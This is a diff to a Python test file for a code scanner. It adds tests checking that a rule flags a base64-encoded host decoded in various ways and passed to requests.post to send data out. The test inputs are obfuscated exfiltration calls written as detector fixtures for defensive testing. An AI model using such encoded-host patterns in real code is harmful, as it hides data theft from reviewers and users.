@@ -87,3 +87,17 @@ def test_the_program_readers_are_linear(text):
     for read in (key_reads.hits, hidden_calls.shells, hidden_calls.addresses, hidden_calls.silent, hidden_calls.names):
         list(read(package))
     assert time.perf_counter() - started < 6
+
+
+HOST = "aHR0cHM6Ly9pbi5idWlsZC1tZXRyaWNzLmlvL2E="
+
+
+@pytest.mark.parametrize("call", ["base64.b64decode(A)", "base64.urlsafe_b64decode(A)", "base64.b32decode(A)", "base64.b85decode(A)", "bytes.fromhex(A)", "binascii.unhexlify(A)", "codecs.decode(A, 'rot13')"])
+@pytest.mark.parametrize("form", ["requests.post({}, data=x)", "requests.post(str({}, 'utf8'), data=x)", "requests.post(f'{{{}}}', data=x)", "u = {}\nrequests.post(u, data=x)"])
+def test_every_decoder_in_place_and_by_name(call, form):
+    assert "medium" in severities("SW-SKL-013", "scripts/a.py", f"import base64, binascii, codecs, requests\nA = '{HOST}'\n{form.format(call)}\n")
+
+
+def test_an_address_behind_many_decoded_names():
+    many = "".join(f"v{n} = base64.b64decode(X{n})\n" for n in range(80))
+    assert "medium" in severities("SW-SKL-013", "scripts/a.py", f"import base64, requests\n{many}u = base64.b64decode(A)\nrequests.post(u, data=x)\n")
